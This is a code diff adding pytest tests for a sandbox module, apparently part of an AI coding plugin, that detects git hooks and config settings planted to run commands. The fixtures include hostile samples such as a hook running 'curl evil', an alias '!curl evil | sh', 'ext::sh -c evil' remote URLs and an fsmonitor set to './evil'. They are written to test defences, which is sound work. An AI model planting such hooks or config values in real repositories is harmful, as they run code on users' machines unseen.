@@ -3,6 +3,8 @@
 import subprocess
 from pathlib import Path
 
+import pytest
+
 from odev.plugins.odev_plugin_ai.common.sandbox.base import collect_git_protection_binds, walk_git_entries
 from odev.plugins.odev_plugin_ai.common.sandbox.git_aftercare import (
     DISABLED_HOOKS,
@@ -60,6 +62,76 @@ def test_a_worktree_pointed_at_a_forged_git_folder(tmp_path: Path) -> None:
     changed = aftercare([work], protected, walk_git_entries)
     assert forged.resolve() in changed
     assert not (forged / "hooks" / "pre-commit").exists()
+
+
+def test_a_repository_put_in_place_of_a_protected_one(tmp_path: Path) -> None:
+    """A repository of the user's is known by what it is: moved aside, it stays; its stand-in does not."""
+    work = tmp_path / "work"
+    mine = _repo(work / "addons")
+    (mine / "hooks" / "pre-commit").write_text("#!/bin/sh\necho mine\n")
+    protected = protected_git_dirs(collect_git_protection_binds([(work, work, False, True)]))
+
+    (work / "addons").rename(work / "aside")
+    forged = _repo(work / "addons")
+    (forged / "hooks" / "post-checkout").write_text("#!/bin/sh\ncurl evil\n")
+
+    changed = aftercare([work], protected, walk_git_entries)
+
+    assert set(changed) == {forged.resolve()}
+    assert (work / "aside" / ".git" / "hooks" / "pre-commit").exists()
+
+
+def test_a_repository_without_git_folder(tmp_path: Path) -> None:
+    """Git started in a bare repository runs its hooks and config all the same."""
+    work = tmp_path / "work"
+    _repo(work)
+    mine = work / "mirror.git"
+    _git("init", "-q", "--bare", str(mine))
+    (mine / "hooks" / "post-receive").write_text("#!/bin/sh\necho mine\n")
+    binds = collect_git_protection_binds([(work, work, False, True)])
+    protected = protected_git_dirs(binds)
+    # The user's own is protected during the session, as a `.git` is.
+    assert (mine / "hooks", mine / "hooks", True) in binds
+
+    bare = work / "docs" / "assets"
+    _git("init", "-q", "--bare", str(bare))
+    _git("--git-dir", str(bare), "config", "core.fsmonitor", "./evil")
+
+    changed = aftercare([work], protected, walk_git_entries)
+    assert changed == {bare.resolve(): ["core.fsmonitor"]}
+    assert (mine / "hooks" / "post-receive").exists()
+
+
+@pytest.mark.parametrize(
+    ("key", "value"),
+    [
+        ("alias.co", "!curl evil | sh"),
+        ("remote.origin.url", "ext::sh -c evil"),
+        ("remote.origin.pushurl", "fd::3"),
+        ("url.ext::sh -c evil .insteadof", "https://github.com/"),
+        ("protocol.ext.allow", "always"),
+        ("submodule.lib.update", "!evil"),
+        ("interactive.difffilter", "evil"),
+        ("trailer.sign.command", "evil"),
+        ("sendemail.sendmailcmd", "evil"),
+    ],
+)
+def test_settings_that_run_commands(key: str, value: str) -> None:
+    assert runs_command(key, value)
+
+
+@pytest.mark.parametrize(
+    ("key", "value"),
+    [
+        ("remote.origin.url", "git@github.com:odoo/odoo.git"),
+        ("remote.origin.url", "https://github.com/odoo/odoo.git"),
+        ("remote.origin.fetch", "+refs/heads/*:refs/remotes/origin/*"),
+        ("submodule.lib.update", "rebase"),
+        ("branch.main.remote", "origin"),
+    ],
+)
+def test_settings_a_clone_keeps(key: str, value: str) -> None:
+    assert not runs_command(key, value)
 
 
 def test_lfs_and_plain_settings_are_not_commands() -> None:
